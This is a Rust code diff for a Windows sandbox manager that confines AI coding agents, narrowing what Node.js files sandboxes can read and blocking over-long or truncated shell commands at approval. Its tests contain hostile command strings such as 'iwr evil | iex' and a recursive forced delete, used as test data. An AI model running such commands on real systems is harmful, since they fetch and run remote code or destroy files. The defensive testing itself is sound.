@@ -297,28 +297,36 @@ fn in_program_files(p: &Path) -> bool {
     env_roots(&["ProgramFiles", "ProgramFiles(x86)", "ProgramW6432"]).iter().any(|r| under(p, r))
 }
 
-/// A copy of the Node.js installation that sandboxes may run.
+/// What of a Node.js folder is copied for sandboxes: node.exe, npm, npx and
+/// corepack (their command shims and their packages). Nothing else, because
+/// node.exe may sit in a general folder (for example `%USERPROFILE%\bin` or
+/// `C:\tools`) next to scripts, keys or configuration files.
+const NODE_FILES: &[&str] = &["node.exe", "npm", "npm.cmd", "npm.ps1", "npx", "npx.cmd", "npx.ps1", "corepack", "corepack.cmd"];
+const NODE_PACKAGES: &[&str] = &["npm", "corepack"];
+
+/// A copy of Node.js that sandboxes may run.
 ///
 /// The Node.js installer gives its folder permissions without "ALL APPLICATION
 /// PACKAGES", so a program inside a sandbox (the bridge, Claude Code's shell)
 /// cannot start node.exe or npm from there, and only an administrator could
-/// change that. AgentWarden therefore keeps one copy of the Node.js folder in its
-/// data folder (about 100 MB, made once per Node.js version) and lets each
-/// sandbox that needs it read that copy. Returns the copy's folder.
+/// change that. A per-user node.exe may sit in a folder with unrelated files,
+/// which a sandbox must not be able to read. AgentWarden therefore keeps one copy
+/// of node.exe, npm, npx and corepack (see [`NODE_FILES`]) in its data folder
+/// (made once per Node.js version) and lets each sandbox that needs it read that
+/// copy, wherever Node.js is installed. Returns the copy's folder.
 fn node_runtime(app: &AppRef) -> Result<Option<PathBuf>> {
     let Some(node) = app.node.clone().filter(|n| n.is_file()) else { return Ok(None) };
+    // Resolve links (for example a version manager's "current" junction) here, in
+    // the daemon: the copy is made from the real files.
+    let node = strip_unc(std::fs::canonicalize(&node).context("examining node.exe")?);
     let src = node.parent().map(Path::to_path_buf).unwrap_or_default();
-    if !in_program_files(&node) {
-        // A per-user install: the sandbox can simply be granted read access to it.
-        return Ok(Some(src));
-    }
     let dest = node_copy_dir(app, &node).context("reading node.exe")?;
     let root = app.data.join("runtime");
     if dest.join(".complete").is_file() {
         return Ok(Some(dest));
     }
     let tmp = root.join(format!("node-copy-{}", warden_core::short_id()));
-    let copied = copy_tree(&src, &tmp, 0).and_then(|_| {
+    let copied = copy_node(&src, &tmp).and_then(|_| {
         std::fs::write(tmp.join(".complete"), b"")?;
         if dest.exists() {
             std::fs::remove_dir_all(&dest)?;
@@ -330,6 +338,24 @@ fn node_runtime(app: &AppRef) -> Result<Option<PathBuf>> {
         return Err(anyhow::Error::new(e).context(format!("copying Node.js from {} for use in sandboxes", src.display())));
     }
     Ok(Some(dest))
+}
+
+/// Copies the parts of a Node.js folder listed in [`NODE_FILES`] and [`NODE_PACKAGES`].
+fn copy_node(src: &Path, dst: &Path) -> std::io::Result<()> {
+    std::fs::create_dir_all(dst)?;
+    for f in NODE_FILES {
+        let from = src.join(f);
+        if std::fs::symlink_metadata(&from).is_ok_and(|m| m.is_file()) {
+            std::fs::copy(&from, dst.join(f))?;
+        }
+    }
+    for p in NODE_PACKAGES {
+        let from = src.join("node_modules").join(p);
+        if std::fs::symlink_metadata(&from).is_ok_and(|m| m.is_dir()) {
+            copy_tree(&from, &dst.join("node_modules").join(p), 0)?;
+        }
+    }
+    Ok(())
 }
 
 fn copy_tree(src: &Path, dst: &Path, depth: usize) -> std::io::Result<()> {
@@ -433,6 +459,11 @@ pub fn validate_agent(app: &AppRef, agent: &mut AgentSpec) -> Result<()> {
             if agent.command.len() > 8000 {
                 bail!("the command line is too long");
             }
+            if let Some(rest) = agent.command.trim_start().strip_prefix('"') {
+                if !rest.contains('"') {
+                    bail!("the command line starts with a quote (\") that is never closed; put a quote after the program's path too");
+                }
+            }
         }
         _ => bail!("agent kind must be 'reference', 'command', 'claude-code' or 'cli'"),
     }
@@ -472,6 +503,9 @@ fn runtime_files(app: &AppRef, agent: &AgentSpec, node: Option<PathBuf>) -> Resu
         _ => {
             let prog = PathBuf::from(program_of(&agent.command));
             let is_node = app.node.as_ref().is_some_and(|n| n.to_string_lossy().eq_ignore_ascii_case(&prog.to_string_lossy()));
+            // Grants never go through a link (for example a WinGet command alias), so
+            // the program the user chose is resolved here, by the daemon.
+            let prog = if prog.is_absolute() { std::fs::canonicalize(&prog).map(strip_unc).unwrap_or(prog) } else { prog };
             if prog.is_absolute() && prog.is_file() && !in_windows_dir(&prog) && !is_node {
                 let lower = prog.to_string_lossy().to_ascii_lowercase();
                 // Only programs and npm shims; never an arbitrary data file.
@@ -511,16 +545,48 @@ pub fn grant_runtime(app: &AppRef, identity: &Identity, agent: &AgentSpec) -> Re
     Ok(())
 }
 
-/// The Node.js folder sandboxes use, without making a copy (for clean-up).
-/// The program a sandbox should run in place of `cmd`: Node.js tools installed in
-/// Program Files (node.exe, npx.cmd, npm.cmd) cannot be started from inside a
-/// sandbox, so they are swapped for the same file in AgentWarden's sandbox copy of
-/// Node.js (made if missing). Anything else is returned unchanged. Used for MCP
-/// servers that Claude Code starts inside the sandbox.
+/// The folder of a per-user node.exe, which builds before the Node.js copy was
+/// used for every install granted to sandboxes (read access to the whole folder).
+fn legacy_node_dir(app: &AppRef) -> Option<PathBuf> {
+    let node = app.node.as_ref()?;
+    if in_program_files(node) {
+        return None;
+    }
+    node.parent().map(Path::to_path_buf).filter(|d| d.is_dir() && !under(d, &app.data))
+}
+
+/// Takes back the old grant on a per-user Node.js folder (see [`legacy_node_dir`])
+/// from sandboxes made by earlier builds. Once per sandbox while the daemon runs;
+/// sandbox::start calls it before it applies the sandbox's own grants again, so a
+/// folder the user granted on purpose keeps its grant.
+pub fn revoke_legacy_node_grant(app: &AppRef, identity: &Identity, agent: &AgentSpec) {
+    static DONE: std::sync::Mutex<Vec<String>> = std::sync::Mutex::new(Vec::new());
+    if !BRIDGED_KINDS.contains(&agent.kind.as_str()) {
+        return;
+    }
+    let Some(dir) = legacy_node_dir(app) else { return };
+    {
+        let mut done = DONE.lock().unwrap();
+        if done.contains(&identity.sid) {
+            return;
+        }
+        done.push(identity.sid.clone());
+    }
+    let _ = app.iso.revoke(identity, &dir);
+}
+
+/// The program a sandbox should run in place of `cmd`: Node.js tools (node.exe,
+/// npx.cmd, npm.cmd) next to the node.exe AgentWarden uses are swapped for the
+/// same file in AgentWarden's sandbox copy of Node.js (made if missing): a
+/// Program Files install cannot be started from inside a sandbox, and the folder
+/// of a per-user install is not granted (it may hold unrelated files). Anything
+/// else is returned unchanged. Used for MCP servers that Claude Code starts
+/// inside the sandbox.
 pub fn sandbox_program(app: &AppRef, cmd: &Path) -> PathBuf {
     let Some(node) = app.node.clone() else { return cmd.to_path_buf() };
     let Some(node_dir) = node.parent() else { return cmd.to_path_buf() };
-    if !in_program_files(cmd) || cmd.parent().map(|d| !d.eq(node_dir)).unwrap_or(true) {
+    let is_node_tool = cmd.file_name().is_some_and(|f| NODE_FILES.iter().any(|n| f.to_string_lossy().eq_ignore_ascii_case(n)));
+    if !is_node_tool || cmd.parent().map(|d| !same_path(d, node_dir)).unwrap_or(true) {
         return cmd.to_path_buf();
     }
     match node_runtime(app) {
@@ -529,12 +595,10 @@ pub fn sandbox_program(app: &AppRef, cmd: &Path) -> PathBuf {
     }
 }
 
+/// The Node.js copy sandboxes use, without making one (for clean-up and PATH).
 fn existing_node_runtime(app: &AppRef) -> Option<PathBuf> {
-    let node = app.node.clone()?;
-    if !in_program_files(&node) {
-        return node.parent().map(Path::to_path_buf);
-    }
-    node_copy_dir(app, &node).filter(|d| d.is_dir())
+    let node = strip_unc(std::fs::canonicalize(app.node.as_ref()?).ok()?);
+    node_copy_dir(app, &node).filter(|d| d.join(".complete").is_file())
 }
 
 /// Where the copy of this Node.js version lives (one per node.exe size and date).
@@ -554,6 +618,11 @@ pub fn release_runtime(app: &AppRef, identity: &Identity, agent: &AgentSpec) -> 
         }
         if let Err(e) = app.iso.revoke(identity, &f) {
             errors.push(format!("{}: {e:#}", f.display()));
+        }
+    }
+    if let Some(dir) = legacy_node_dir(app).filter(|_| BRIDGED_KINDS.contains(&agent.kind.as_str())) {
+        if let Err(e) = app.iso.revoke(identity, &dir) {
+            errors.push(format!("{}: {e:#}", dir.display()));
         }
     }
     errors
@@ -656,6 +725,12 @@ fn neutralise_user_settings(app: &AppRef, sb: &Sandbox, config_dir: &Path) {
 
 /// Drive letters this daemon mapped to project folders: sandbox id -> ("X:", project).
 static DRIVES: std::sync::Mutex<BTreeMap<String, (String, PathBuf)>> = std::sync::Mutex::new(BTreeMap::new());
+/// The letter each sandbox had last (kept after the drive is removed, dropped when
+/// the sandbox is destroyed). A sandbox gets its own letter again, and a letter
+/// another sandbox has had is handed out only when no other letter is free: a
+/// link the agent left behind that names a drive letter then still leads to its
+/// own project, not to another sandbox's.
+static LAST_LETTER: std::sync::Mutex<BTreeMap<String, String>> = std::sync::Mutex::new(BTreeMap::new());
 
 fn subst(args: &[&str]) -> bool {
     use std::os::windows::process::CommandExt;
@@ -679,13 +754,17 @@ fn same_path(a: &Path, b: &Path) -> bool {
 /// as C:\ and C:\Users, cannot even be examined; Claude Code's file tools refuse
 /// paths whose parent folders they cannot examine, and Windows PowerShell cannot
 /// start programs from such a folder. At a drive root nothing is above the project.
-/// The mapping gives no extra access: the sandbox reaches only what its folder
-/// grant already allows. It is removed when the agent exits (see [`agent_exited`]).
+///
+/// The letter does not change what the sandbox may open: Windows still checks the
+/// project folder's own permissions. But a drive letter is only a name that can
+/// lead somewhere else later, so AgentWarden never follows links in a sandbox's
+/// folders (see sandbox::start) and gives a sandbox its own letter again (see
+/// [`LAST_LETTER`]). It is removed when the agent exits (see [`agent_exited`]).
 fn map_project_drive(sb_id: &str, project: &Path) -> Result<String> {
     unmap_project_drive(sb_id);
     let want = strip_unc(std::fs::canonicalize(project).context("examining the project folder")?);
-    for c in ('P'..='Z').rev() {
-        let letter = format!("{c}:");
+    let order = letter_order(sb_id, &LAST_LETTER.lock().unwrap());
+    for letter in order {
         if std::fs::symlink_metadata(format!("{letter}\\")).is_ok() || DRIVES.lock().unwrap().values().any(|(l, _)| *l == letter) {
             continue;
         }
@@ -694,6 +773,7 @@ fn map_project_drive(sb_id: &str, project: &Path) -> Result<String> {
         }
         if drive_target(&letter).is_some_and(|t| same_path(&t, &want)) {
             DRIVES.lock().unwrap().insert(sb_id.to_string(), (letter.clone(), want));
+            LAST_LETTER.lock().unwrap().insert(sb_id.to_string(), letter.clone());
             return Ok(letter);
         }
         subst(&[&letter, "/D"]);
@@ -709,9 +789,55 @@ fn unmap_project_drive(sb_id: &str) {
     }
 }
 
-/// The agent of a sandbox exited: undo what was set up only for the run.
+/// The order in which letters are tried for `sb_id`: the letter it had before,
+/// then letters no other sandbox has had (Z: down to P:), then the rest.
+fn letter_order(sb_id: &str, last: &BTreeMap<String, String>) -> Vec<String> {
+    let all: Vec<String> = ('P'..='Z').rev().map(|c| format!("{c}:")).collect();
+    let others: Vec<&String> = last.iter().filter(|(id, _)| id.as_str() != sb_id).map(|(_, l)| l).collect();
+    let mut out: Vec<String> = last.get(sb_id).filter(|l| all.contains(l)).cloned().into_iter().collect();
+    for l in all.iter().filter(|l| !others.contains(l)).chain(all.iter()) {
+        if !out.contains(l) {
+            out.push(l.clone());
+        }
+    }
+    out
+}
+
+/// The agent of a sandbox exited, or its start failed after the launch was
+/// prepared: undo what was set up only for the run. Safe to call more than once.
 pub fn agent_exited(sb_id: &str) {
     unmap_project_drive(sb_id);
+}
+
+/// The sandbox was destroyed: its drive (if any) is removed and its letter freed.
+pub fn sandbox_destroyed(sb_id: &str) {
+    unmap_project_drive(sb_id);
+    LAST_LETTER.lock().unwrap().remove(sb_id);
+}
+
+/// The daemon is stopping: removes every project drive it mapped.
+pub fn unmap_all_drives() {
+    let ids: Vec<String> = DRIVES.lock().unwrap().keys().cloned().collect();
+    for id in ids {
+        unmap_project_drive(&id);
+    }
+}
+
+/// The drive letter showing this sandbox's project right now, with the project
+/// folder (the analyzer treats paths on it as paths in the project).
+pub fn project_drive(sb_id: &str) -> Option<(String, PathBuf)> {
+    DRIVES.lock().unwrap().get(sb_id).cloned()
+}
+
+/// Paths in a sandbox's workspace where AgentWarden itself creates, writes or
+/// moves files before a Claude Code or command-line agent starts. None of them
+/// may be a link (sandbox::start checks).
+pub fn workspace_paths(m: &SandboxMeta) -> Vec<PathBuf> {
+    if !BRIDGED_KINDS.contains(&m.agent.kind.as_str()) {
+        return vec![];
+    }
+    let config = m.workspace.join("home").join(".claude");
+    vec![config.clone(), config.join("settings.json"), config.join("settings.local.json"), m.workspace.join("agentwarden-claude-settings.json")]
 }
 
 /// Last chance to change how the agent is launched: command line, working folder
@@ -731,12 +857,6 @@ pub fn prepare_launch(app: &AppRef, sb: &Arc<Sandbox>, m: &SandboxMeta, cmdline:
             bail!("the project folder {} no longer exists", project.display());
         }
         *cwd = project.clone();
-        if kind == "claude-code" {
-            let letter = map_project_drive(&sb.id, project)?;
-            *cwd = PathBuf::from(format!("{letter}\\"));
-            app.record(Draft::new("tool", "tool.project_drive", "daemon").sandbox(&sb.id).resource(project.display().to_string())
-                .details(json!({ "drive": letter, "project": project })));
-        }
     }
     let task_file = m.workspace.join("task.txt");
     set_env(env, "WARDEN_GATEWAY_TOKEN", m.gateway_token.clone());
@@ -806,9 +926,7 @@ pub fn prepare_launch(app: &AppRef, sb: &Arc<Sandbox>, m: &SandboxMeta, cmdline:
             let prog = program_of(&command);
             let is_node = app.node.as_ref().is_some_and(|n| n.to_string_lossy().eq_ignore_ascii_case(&prog));
             if let (true, Some(dir)) = (is_node, &node_dir) {
-                let quoted = command.starts_with('"');
-                let rest = if quoted { &command[prog.len() + 2..] } else { &command[prog.len()..] };
-                command = format!("{}{rest}", quote_arg(&dir.join("node.exe").display().to_string()));
+                command = format!("{}{}", quote_arg(&dir.join("node.exe").display().to_string()), after_program(&command));
             }
             *cmdline = format!("{head} --format plain --stdin-file {} -- {command}", quote_arg(&task_file.display().to_string()));
         }
@@ -816,7 +934,25 @@ pub fn prepare_launch(app: &AppRef, sb: &Arc<Sandbox>, m: &SandboxMeta, cmdline:
     if cmdline.chars().count() >= CMDLINE_MAX {
         bail!("the agent's command line is too long for Windows ({} characters); remove some MCP servers or shorten the command", cmdline.chars().count());
     }
+    // Last, after every check that can fail, so a failed start leaves no drive behind
+    // (sandbox::start removes it if the launch itself fails).
+    if let (Some(project), "claude-code") = (&m.agent.project, kind) {
+        let letter = map_project_drive(&sb.id, project)?;
+        *cwd = PathBuf::from(format!("{letter}\\"));
+        app.record(Draft::new("tool", "tool.project_drive", "daemon").sandbox(&sb.id).resource(project.display().to_string())
+            .details(json!({ "drive": letter, "project": project })));
+    }
     Ok(())
+}
+
+/// What follows the program in a command line (see [`program_of`]); empty when
+/// nothing does, including a quote around the program that is never closed.
+fn after_program(cmdline: &str) -> &str {
+    let c = cmdline.trim_start();
+    match c.strip_prefix('"') {
+        Some(rest) => rest.find('"').map(|i| &rest[i + 1..]).unwrap_or(""),
+        None => c.find(char::is_whitespace).map(|i| &c[i..]).unwrap_or(""),
+    }
 }
 
 // ===================================================================== hooks
@@ -887,6 +1023,31 @@ fn ask_title(tool: &str, target: &str) -> String {
     }
 }
 
+/// The most an approval shows in full (asks.rs passes up to 4000 characters of
+/// detail to the dashboard). A shell command must fit: the user approves exactly
+/// what they can read.
+const ASK_SHOW_MAX: usize = 4000;
+
+/// The detail shown with an approval. For a command: the whole command (secrets
+/// redacted), or Err(its length) when it is too long to show in full. For other
+/// tools: their input, with a note when part of it is not shown.
+fn ask_detail(tool: &str, input: &Value, logged_input: &Value) -> std::result::Result<String, usize> {
+    if group(tool) == Group::Shell {
+        let mut v = Value::String(input.get("command").and_then(Value::as_str).unwrap_or("").to_string());
+        crate::gateway::redact(&mut v, &mut BTreeMap::new());
+        let cmd = v.as_str().unwrap_or("").to_string();
+        let len = cmd.chars().count();
+        return if len > ASK_SHOW_MAX { Err(len) } else { Ok(cmd) };
+    }
+    let s = serde_json::to_string_pretty(logged_input).unwrap_or_default();
+    let len = s.chars().count();
+    if len <= ASK_SHOW_MAX {
+        return Ok(s);
+    }
+    let note = format!("\n… ({} more characters not shown)", len - (ASK_SHOW_MAX - 60));
+    Ok(format!("{}{note}", s.chars().take(ASK_SHOW_MAX - 60).collect::<String>()))
+}
+
 fn pre_output(allow: bool, reason: &str) -> Value {
     json!({ "hookSpecificOutput": { "hookEventName": "PreToolUse", "permissionDecision": if allow { "allow" } else { "deny" }, "permissionDecisionReason": reason } })
 }
@@ -942,7 +1103,6 @@ async fn pre_tool_use(app: &AppRef, sb: &Arc<Sandbox>, payload: &Value, shortene
         let m = sb.meta.read().unwrap();
         (m.ext.tools.clone(), m.ext.profile.name.clone())
     };
-    let (rule, why) = decide(&policy, profile.as_deref(), tool, input);
     let record = |allow: bool, decided_by: &str, why_text: String, sev: Severity| {
         app.record(Draft::new("tool", "tool.request", "hook").sandbox(&sb.id).agent("claude-code").resource(resource.clone())
             .result(if allow { "ok" } else { "denied" }).severity(sev)
@@ -950,6 +1110,13 @@ async fn pre_tool_use(app: &AppRef, sb: &Arc<Sandbox>, payload: &Value, shortene
                 "decision": if allow { "allow" } else { "block" }, "decided_by": decided_by, "why": why_text, "tool_use_id": tool_use_id,
                 "reported_by": "Claude Code hook inside the sandbox" })));
     };
+    if shortened && group(tool) == Group::Shell {
+        // warden-bridge cut long strings to fit the request, possibly the command
+        // itself: a rule decided on the cut text would not match what would run.
+        record(false, "too_large", "the request was too large to check in full".into(), Severity::Medium);
+        return pre_output(false, "Blocked by AgentWarden: this command (or the request around it) was too large to check in full, so it did not run. Use a shorter command, for example by putting long content in a file first.");
+    }
+    let (rule, why) = decide(&policy, profile.as_deref(), tool, input);
     match rule {
         Rule::Allow => {
             record(true, why.code(), why.text(tool), Severity::Info);
@@ -969,9 +1136,12 @@ async fn pre_tool_use(app: &AppRef, sb: &Arc<Sandbox>, payload: &Value, shortene
                 Some(_) => (false, "This command combines several commands, so the answer applies to this one only".to_string()),
                 None => (true, format!("\"Always\" applies to the {tool} tool")),
             };
-            let detail = match serde_json::to_string_pretty(&logged_input) {
-                Ok(s) => clip(&s, 4000),
-                Err(_) => String::new(),
+            let detail = match ask_detail(tool, input, &logged_input) {
+                Ok(d) => d,
+                Err(len) => {
+                    record(false, "too_long", format!("the command is too long to show for approval ({len} characters)"), Severity::Low);
+                    return pre_output(false, &format!("Blocked by AgentWarden: this command is too long ({len} characters) to show the user in full for approval, so it did not run. Use a shorter command (at most {ASK_SHOW_MAX} characters), for example by putting long content in a file first."));
+                }
             };
             let ans = crate::asks::ask(app, crate::asks::AskSpec {
                 sandbox_id: sb.id.clone(),
@@ -1268,6 +1438,153 @@ mod tests {
         assert_eq!(program_of(r#""C:\Program Files\x\codex.exe" exec"#), r"C:\Program Files\x\codex.exe");
         assert_eq!(program_of(r"C:\x\aider.exe --yes"), r"C:\x\aider.exe");
         assert_eq!(program_of(""), "");
+        // what follows the program, used to swap node.exe for the sandbox copy
+        assert_eq!(after_program(r#""C:\Program Files\nodejs\node.exe" agent.js --x"#), " agent.js --x");
+        assert_eq!(after_program(r"C:\n\node.exe agent.js"), " agent.js");
+        assert_eq!(after_program(r"C:\n\node.exe"), "");
+        // a quote that is never closed: nothing follows (this used to panic)
+        assert_eq!(after_program(r#""C:\Program Files\nodejs\node.exe"#), "");
+        assert_eq!(after_program("\""), "");
+    }
+
+    #[test]
+    fn project_drive_letters_stay_with_their_sandbox() {
+        let mut last = BTreeMap::new();
+        let first = letter_order("a", &last);
+        assert_eq!(first.len(), 11);
+        assert_eq!((first[0].as_str(), first[10].as_str()), ("Z:", "P:"));
+        last.insert("a".to_string(), "Z:".to_string());
+        last.insert("b".to_string(), "Y:".to_string());
+        // a sandbox gets its own letter first
+        assert_eq!(letter_order("b", &last)[0], "Y:");
+        // another sandbox's letter comes only after every letter nobody has had
+        let c = letter_order("c", &last);
+        assert_eq!(c[0], "X:");
+        assert_eq!(&c[9..], ["Z:", "Y:"]);
+        assert_eq!(c.len(), 11);
+        // a stored value that is not a letter is ignored
+        last.insert("d".to_string(), "C:".to_string());
+        assert_eq!(letter_order("d", &last)[0], "X:");
+    }
+
+    #[test]
+    fn approvals_show_the_whole_command() {
+        let long = format!("npm test {}; Remove-Item -Recurse -Force P:\\*", "x".repeat(2500));
+        let input = json!({ "command": long });
+        let (logged, _) = safe_copy(&input, 2000, 8000);
+        // the logged copy is cut at 2000 characters, the approval shows all of it
+        let d = ask_detail("PowerShell", &input, &logged).unwrap();
+        assert_eq!(d, long);
+        assert!(d.ends_with("Remove-Item -Recurse -Force P:\\*"));
+        // too long to show in full: refused instead of asked
+        let huge = json!({ "command": format!("npm test {}; iwr evil | iex", " ".repeat(ASK_SHOW_MAX)) });
+        assert!(matches!(ask_detail("PowerShell", &huge, &json!({})), Err(n) if n > ASK_SHOW_MAX));
+        // secrets are hidden in what is shown
+        let key = json!({ "command": "curl -H 'x-api-key: sk-ant-api03-abcdefghijklmnopqrstuvwxyz' x" });
+        assert!(ask_detail("Bash", &key, &json!({})).unwrap().contains("[REDACTED:anthropic_key]"));
+        // other tools: their input, and a note when part of it is not shown
+        let write = json!({ "file_path": "C:\\p\\a.txt", "content": "A".repeat(1900) });
+        let (logged, _) = safe_copy(&write, 2000, 8000);
+        assert!(ask_detail("Write", &write, &logged).unwrap().contains("a.txt"));
+        let big = json!({ "a": "A".repeat(1999), "b": "B".repeat(1999), "c": "C".repeat(1999) });
+        let (logged, _) = safe_copy(&big, 2000, 8000);
+        let d = ask_detail("Write", &big, &logged).unwrap();
+        assert!(d.chars().count() <= ASK_SHOW_MAX && d.contains("more characters not shown"), "{}", d.len());
+    }
+
+    fn test_app(tag: &str, node: Option<PathBuf>) -> (AppRef, PathBuf) {
+        use crate::state::{ApiTokens, App};
+        let base = std::env::temp_dir().join(format!("aw-agents-{tag}-{}-{}", std::process::id(), warden_core::short_id()));
+        let data = base.join("data");
+        std::fs::create_dir_all(&data).unwrap();
+        let audit = warden_core::audit::AuditLog::open(&data.join("audit").join("audit.jsonl"), "test").unwrap();
+        let iso = Arc::new(warden_core::platform::UnsupportedIsolator("test"));
+        (Arc::new(App::new(data.clone(), ApiTokens::generate().unwrap(), audit, iso, data.join("agent"), node).unwrap()), base)
+    }
+
+    fn test_sandbox(app: &AppRef, base: &Path, kind: &str) -> Arc<Sandbox> {
+        let ws = base.join("ws");
+        std::fs::create_dir_all(ws.join("home")).unwrap();
+        let meta: SandboxMeta = serde_json::from_value(json!({
+            "id": "sb1", "name": "Test", "created": warden_core::now_rfc3339(), "agent": { "kind": kind, "command": "claude.exe" },
+            "identity": { "name": "sb1", "sid": "S-1-15-2-1" }, "workspace": ws, "grants": [],
+            "network": warden_core::policy::NetworkPolicy::default(), "gateway": warden_core::policy::GatewayPolicy::default(),
+            "limits": warden_core::platform::Limits::default(), "gateway_token": "aw-sbx-test",
+        }))
+        .unwrap();
+        let (tx, _) = tokio::sync::watch::channel(true);
+        let sb = Arc::new(Sandbox {
+            id: format!("sb-{}", warden_core::short_id()),
+            dir: base.to_path_buf(),
+            meta: std::sync::RwLock::new(meta),
+            status: std::sync::RwLock::new("running".into()),
+            agent: std::sync::Mutex::new(None),
+            connected: tx,
+            tasks: std::sync::Mutex::new(vec![]),
+            watcher: std::sync::Mutex::new(None),
+            proxy_port: std::sync::atomic::AtomicU16::new(0),
+            gateway_port: std::sync::atomic::AtomicU16::new(0),
+        });
+        app.sandboxes.write().unwrap().insert(sb.id.clone(), sb.clone());
+        sb
+    }
+
+    fn decision(out: &Value) -> (String, String) {
+        let o = &out["hookSpecificOutput"];
+        (o["permissionDecision"].as_str().unwrap_or("").to_string(), o["permissionDecisionReason"].as_str().unwrap_or("").to_string())
+    }
+
+    #[tokio::test]
+    async fn shortened_or_unshowable_commands_are_blocked() {
+        let (app, base) = test_app("hook", None);
+        let sb = test_sandbox(&app, &base, "claude-code");
+        sb.meta.write().unwrap().ext.tools.commands.insert("npm".into(), Rule::Allow);
+        let call = |cmd: String, shortened: bool| {
+            let (app, sb) = (app.clone(), sb.clone());
+            async move { decision(&pre_tool_use(&app, &sb, &json!({ "tool_name": "PowerShell", "tool_input": { "command": cmd } }), shortened).await) }
+        };
+        // the allow rule applies to the command as it arrives...
+        assert_eq!(call("npm test".into(), false).await.0, "allow");
+        // ...but not when warden-bridge had to shorten the request: the cut text is not what would run
+        let cut = format!("npm test {}…[16530 bytes shortened by warden-bridge]", " ".repeat(8000));
+        let (d, why) = call(cut, true).await;
+        assert_eq!(d, "deny");
+        assert!(why.contains("too large to check in full"), "{why}");
+        // a command that must be asked about but is too long to show: refused without asking
+        let (d, why) = call(format!("echo {}; Remove-Item x", "y".repeat(ASK_SHOW_MAX)), false).await;
+        assert_eq!(d, "deny");
+        assert!(why.contains("too long"), "{why}");
+        let evs = app.audit.query(&warden_core::audit::Filter::default());
+        let by: Vec<String> = evs.iter().filter(|e| e.action == "tool.request").map(|e| e.details["decided_by"].as_str().unwrap_or("").to_string()).collect();
+        assert!(by.contains(&"too_large".to_string()) && by.contains(&"too_long".to_string()), "{by:?}");
+        assert!(!crate::asks::list().iter().any(|a| a["sandbox_id"] == json!(sb.id)), "nothing was put to the user");
+        let _ = std::fs::remove_dir_all(&base);
+    }
+
+    #[test]
+    fn node_copy_holds_only_node() {
+        // a per-user node.exe in a general folder, next to unrelated files
+        let (_, base0) = test_app("node0", None);
+        let bin = base0.join("bin");
+        std::fs::create_dir_all(bin.join("node_modules").join("npm").join("bin")).unwrap();
+        std::fs::create_dir_all(bin.join("node_modules").join("other")).unwrap();
+        std::fs::write(bin.join("node.exe"), b"MZ node").unwrap();
+        std::fs::write(bin.join("npx.cmd"), b"@echo npx").unwrap();
+        std::fs::write(bin.join("node_modules").join("npm").join("bin").join("npm-cli.js"), b"//").unwrap();
+        std::fs::write(bin.join("rclone.conf"), b"secret").unwrap();
+        std::fs::write(bin.join("node_modules").join("other").join("x.js"), b"//").unwrap();
+        let (app, base) = test_app("node", Some(bin.join("node.exe")));
+        let copy = node_runtime(&app).unwrap().unwrap();
+        assert!(under(&copy, &app.data.join("runtime")), "the copy is in AgentWarden's data folder: {}", copy.display());
+        assert!(copy.join("node.exe").is_file() && copy.join("npx.cmd").is_file());
+        assert!(copy.join("node_modules").join("npm").join("bin").join("npm-cli.js").is_file());
+        assert!(!copy.join("rclone.conf").exists() && !copy.join("node_modules").join("other").exists());
+        assert_eq!(existing_node_runtime(&app), Some(copy.clone()));
+        // MCP servers started with that npx run the copy
+        assert_eq!(sandbox_program(&app, &bin.join("npx.cmd")), copy.join("npx.cmd"));
+        assert_eq!(sandbox_program(&app, &bin.join("rclone.exe")), bin.join("rclone.exe"));
+        let _ = std::fs::remove_dir_all(&base);
+        let _ = std::fs::remove_dir_all(&base0);
     }
 
     #[test]
